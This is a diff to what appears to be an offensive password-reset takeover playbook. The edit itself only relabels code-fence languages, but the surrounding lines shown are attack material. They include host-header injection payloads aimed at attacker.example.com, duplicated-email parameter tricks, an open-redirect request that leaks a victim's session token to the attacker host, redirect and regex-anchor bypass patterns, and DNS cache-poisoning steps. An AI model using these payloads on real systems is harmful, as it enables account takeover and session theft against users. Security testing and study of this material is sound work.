@@ -95,7 +95,7 @@ email=victim@target.example.com
 
 Full list (inject one at a time):
 
-```
+```text
 X-Forwarded-Host: attacker.example.com
 X-Host: attacker.example.com
 X-Forwarded-Server: attacker.example.com
@@ -154,7 +154,7 @@ Content-Type: application/json
 
 Common parameter names:
 
-```
+```text
 resetPasswordUrl, callback_url, redirect_uri, return_url, next, returnTo, successUrl, continueUrl
 ```
 
@@ -166,7 +166,7 @@ curl -s -X POST https://target.example.com/api/password-reset \
 
 ### Email parameter manipulation
 
-```
+```text
 email=victim@target.example.com&email=attacker@attacker.example.com
 {"email": ["victim@target.example.com", "attacker@attacker.example.com"]}
 email=victim@target.example.com,attacker@attacker.example.com
@@ -205,7 +205,7 @@ Use captured token on legitimate endpoint:
 
 ## Variant 6: Open Redirect + Auth Token in URL
 
-```
+```http
 GET /authorize?redirectedFrom=http://attacker.example.com&status=login HTTP/1.1
 Host: target.example.com
 Cookie: [victim session]
@@ -216,7 +216,7 @@ Location: http://attacker.example.com/authorize-token?token=VICTIM_SESSION_TOKEN
 
 Open redirect bypass patterns:
 
-```
+```text
 redirectedFrom=http://attacker.example.com
 redirectedFrom=https://target.example.com.attacker.example.com
 redirectedFrom=https://target.example.com@attacker.example.com
@@ -247,7 +247,7 @@ done < subdomains.txt
 
 ### Stage 2: IBM HTTP Server regex anchor bypass
 
-```
+```text
 # Vulnerable pattern (no $ anchor):
 ^www\.target\.example\.com
 
@@ -298,7 +298,7 @@ no DNSSEC; ability to trigger queries to target mail domain.
 
 ### Step 1: Identify resolver properties
 
-```
+```text
 test@0100000001.analysis.attacker.example.com
 ```
 
@@ -312,7 +312,7 @@ EDNS buffer size.
 
 ### Step 3: Kaminsky-style poisoning
 
-```
+```text
 1. Trigger reset for victim@target-mail.example.com
 2. App resolves target-mail.example.com MX
 3. Flood resolver with spoofed DNS responses matching: transaction ID + source port + query name
@@ -322,7 +322,7 @@ EDNS buffer size.
 
 ### Key statistics (146 tested apps)
 
-```
+```text
 DNSSEC enforcement:        9/146   (6.2%)
 DNS cookies:               1/146   (0.7%)
 0x20 encoding:             0/146   (0.0%)
